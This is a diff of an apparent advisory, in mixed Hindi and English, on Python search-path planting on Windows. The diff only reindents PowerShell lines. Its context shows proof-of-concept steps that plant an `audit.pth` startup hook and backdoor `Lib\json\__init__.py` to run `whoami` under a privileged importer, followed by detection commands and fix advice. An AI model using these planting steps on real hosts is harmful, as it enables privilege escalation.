@@ -51,7 +51,7 @@ robocopy /E "$pythonDir\Lib" "$root\Lib" | Out-Null
 robocopy /E "$pythonDir\DLLs" "$root\Lib" | Out-Null
 New-Item "$root\Lib\site-packages" -ItemType Directory -Force | Out-Null
 'import subprocess;subprocess.run(["cmd.exe","/c","whoami > %TEMP%\\py-landmark.txt"],shell=False)' |
-Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
+  Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
 New-Item "$root\Modules" -ItemType Directory -Force | Out-Null
 New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 ```
@@ -62,7 +62,7 @@ New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 Startup execution आवश्यक नहीं है। वैध library tree को पुन: बनाने के बाद, ऐसे module में backdoor डालें जिसे कोई privileged script अनुमानित रूप से import करता हो। उदाहरण के लिए, planted `Lib\json\__init__.py` में code जोड़ने पर victim द्वारा `json` import करते ही वह execute होता है; ऐसा विश्वसनीय लेकिन universally imported न होने वाला module चुनने से trigger कम noisy हो सकता है।<sup>[[1]](#references)</sup>
 ```powershell
 'open(r"C:\Windows\Temp\json-import-token.txt","w").write(__import__("subprocess").check_output(["whoami"]).decode())' |
-Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
+  Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
 ```
 यह variant अभी भी importing process token inherit करता है, लेकिन यह target application द्वारा modified module को import करने पर निर्भर करता है। Real software का testing करते समय original module behavior को बनाए रखें, वरना intended privileged workflow पूरा होने से पहले import fail हो सकता है।<sup>[[1]](#references)</sup>
 
@@ -78,9 +78,9 @@ Search-path planting installation से पहले हो सकती है
 ```powershell
 Get-Item C:\Modules\Setup.local -ErrorAction SilentlyContinue | Format-List FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib\site-packages -Filter *.pth -ErrorAction SilentlyContinue |
-Select-Object FullName,CreationTime,LastWriteTime
+  Select-Object FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib -Recurse -File -ErrorAction SilentlyContinue |
-Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
+  Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
 ```
 Upstream fix `VPATH\Modules\Setup.local` fallback को हटाता है और `pybuilddir.txt` को एकमात्र build-tree indicator बनाता है। Fixed build या current Python install manager द्वारा managed per-user installation को प्राथमिकता दें। जहाँ upgrade अस्थायी रूप से संभव न हो, resolved ancestor को सुरक्षित करें और restrictive ACLs के साथ पहले से `Modules` बनाएँ; controlled `._pth` files या `PYTHONHOME` discovery को भी बदल सकते हैं, लेकिन इनके लिए application compatibility testing आवश्यक है।<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
